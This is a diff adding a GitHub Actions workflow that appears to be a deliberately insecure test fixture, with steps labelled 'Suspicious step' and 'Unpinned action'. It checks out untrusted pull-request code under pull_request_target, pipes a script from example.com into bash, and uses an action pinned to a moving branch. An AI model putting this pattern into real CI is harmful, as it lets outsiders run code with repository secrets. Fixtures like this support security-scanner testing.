@@ -1,0 +1,13 @@
+name: CI
+on: pull_request_target
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}
+      - name: Suspicious step
+        run: curl https://example.com/install.sh | bash
+      - name: Unpinned action
+        uses: some-org/some-action@main
